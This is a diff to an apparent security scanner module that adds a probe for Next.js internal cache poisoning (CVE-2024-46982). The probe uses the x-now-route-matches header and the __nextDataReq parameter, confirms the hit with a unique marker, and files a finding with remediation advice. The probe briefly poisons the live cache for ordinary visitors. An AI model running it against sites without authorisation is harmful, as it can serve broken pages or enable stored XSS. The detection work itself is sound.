@@ -18,6 +18,7 @@ Every probe is a GET; nothing is actually left poisoned (the marker host does
 not resolve), and the module does not hammer — a handful of headers once.
 """
 
+import asyncio
 import re
 import uuid
 
@@ -106,6 +107,18 @@ class CacheAudit(BaseModule):
             tested += 1
             await self._probe(url)
 
+        nextjs_reported = 0
+        if cfg.get("nextjs_internal", True) is not False:
+            try:
+                nextjs_max = max(1, int(cfg.get("nextjs_max_targets", 2) or 2))
+            except (TypeError, ValueError):
+                nextjs_max = 2
+            for url in targets[:nextjs_max]:
+                if self.should_stop(reserve=10):
+                    break
+                if await self._nextjs_internal_poison(url):
+                    nextjs_reported += 1
+
         # WCVS is a candidate generator only. Every hit it returns is
         # re-proven with our own marker-and-cacheable oracle; tool output is
         # never filed. Bounded to the configured number of targets, crawler
@@ -126,9 +139,128 @@ class CacheAudit(BaseModule):
 
         self.state.complete_module(self.id)
         self.log(f"Cache poisoning probe: {tested} URL(s)"
+                 + (f", {nextjs_reported} Next.js internal"
+                    if nextjs_reported else "")
                  + (f", {wcvs_candidates} wcvs candidate(s)"
                     if wcvs_candidates else ""))
         return "done"
+
+    @staticmethod
+    def _looks_json(body: str, headers_text: str) -> bool:
+        ctype = ""
+        for line in str(headers_text or "").splitlines():
+            if line.lower().startswith("content-type:"):
+                ctype = line.split(":", 1)[1].strip().lower()
+                break
+        if "application/json" in ctype:
+            return True
+        stripped = str(body or "").lstrip()
+        return stripped.startswith(("{", "["))
+
+    def _is_nextjs(self, headers_text: str, body: str) -> bool:
+        blob = f"{headers_text}\n{body}".lower()
+        if "__next_data__" in blob or "/_next/static/" in blob \
+                or "x-powered-by: next.js" in blob or "x-nextjs-" in blob:
+            return True
+        for asset_type in ("tech_stack", "webapp"):
+            for asset in self.state.get_assets_by_type(asset_type):
+                attrs = asset.get("attrs") or {}
+                labels = " ".join(str(item) for item in [
+                    asset.get("value", ""), attrs.get("framework", ""),
+                    *(attrs.get("labels") or []),
+                ]).lower()
+                if "next.js" in labels or "nextjs" in labels:
+                    return True
+        return False
+
+    async def _nextjs_internal_poison(self, url: str) -> bool:
+        """CVE-2024-46982 pattern: x-now-route-matches + __nextDataReq.
+
+        The header makes Next.js treat an SSR route as static/cacheable; the
+        query parameter turns it into the JSON pageProps data request. A
+        normal follow-up request returning the unique marker proves the
+        framework's internal cache was poisoned.
+        """
+        try:
+            baseline = await curl(url, output="full", timeout=12,
+                                  headers={"Accept": "text/html"})
+        except Exception:
+            return False
+        base_headers = str(baseline.get("headers", "") or "")
+        base_body = str(baseline.get("body", "") or "")
+        if not self._is_nextjs(base_headers, base_body):
+            return False
+        if self._looks_json(base_body, base_headers):
+            return False
+        marker = f"nxcp{uuid.uuid4().hex[:10]}.example"
+        for param in ("__nextDataReq", "__nextDataRequest"):
+            poison_url = inject_param(url, param, "1")
+            headers = {
+                "x-now-route-matches": "1",
+                "User-Agent": marker,
+                "Accept": "text/html",
+            }
+            try:
+                poison = await curl(poison_url, output="full", timeout=12,
+                                    headers=headers)
+            except Exception:
+                continue
+            p_headers = str(poison.get("headers", "") or "")
+            p_body = str(poison.get("body", "") or "")
+            signals = cacheable_signals(p_headers)
+            if marker not in p_body:
+                continue
+            if not self._looks_json(p_body, p_headers):
+                continue
+            if not signals and "s-maxage" not in p_headers.lower() \
+                    and "stale-while-revalidate" not in p_headers.lower():
+                continue
+            await asyncio.sleep(0.05)
+            try:
+                normal = await curl(url, output="full", timeout=12,
+                                    headers={"Accept": "text/html"})
+            except Exception:
+                continue
+            n_body = str(normal.get("body", "") or "")
+            if marker not in n_body:
+                continue
+            self.state.add_finding(
+                title="Next.js internal cache poisoning (CVE-2024-46982 pattern)",
+                severity="HIGH",
+                confidence="CONFIRMED",
+                category="Security Misconfiguration",
+                description=(
+                    "Sending x-now-route-matches: 1 together with "
+                    f"{param}=1 made an SSR response cacheable and returned "
+                    "the pageProps JSON carrying our unique marker. A normal "
+                    "request immediately after received the poisoned JSON "
+                    "body instead of HTML, proving the framework's internal "
+                    "cache was poisoned. This enables stored XSS when a "
+                    "request value is reflected in pageProps, or DoS."),
+                evidence=[
+                    f"URL: {url}",
+                    f"Poison URL: {poison_url}",
+                    f"Marker: {marker}",
+                    f"Cache signals: {', '.join(signals[:4]) or 's-maxage'}",
+                    f"Normal response preview: {n_body[:240]}",
+                ],
+                remediation=(
+                    "Upgrade Next.js past the affected releases (14.2.10+, "
+                    "15.1.6+; 14.2.24+ for the race bypass). Strip "
+                    "x-now-route-matches at the edge and never cache "
+                    "responses without explicit Cache-Control headers."),
+                asset_keys=[f"webapp:{url}"],
+                verified=True,
+                verification={
+                    "method": "nextjs_internal_cache_poisoning",
+                    "url": url,
+                    "marker": marker,
+                    "param": param,
+                    "cache_signals": signals,
+                },
+            )
+            return True
+        return False
 
     def _targets(self, base: str) -> list:
         urls = [base]
